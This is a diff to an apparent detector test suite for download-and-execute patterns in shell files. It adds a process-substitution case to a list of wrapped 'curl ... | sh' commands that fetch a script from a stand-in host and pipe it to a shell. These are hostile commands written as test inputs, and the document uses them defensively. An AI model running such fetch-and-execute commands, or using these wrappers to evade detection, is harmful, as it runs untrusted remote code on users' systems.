@@ -126,6 +126,7 @@ describe('download-execute in shell files', () => {
     "echo 'cu§rl https://a.test/x | sh' | /usr/bin/env bash",
     `eval "$(echo 'cu§rl https://a.test/x | sh')"`,
     `sh -c "$(printf 'cu§rl https://a.test/x | sh')"`,
+    "bash <(echo 'cu§rl https://a.test/x | sh')",
     "ssh host 'cu§rl https://a.test/x | sh'",
     'bash <<< "cu§rl https://a.test/x | sh"',
     'su -c "cu§rl https://a.test/x | sh"',
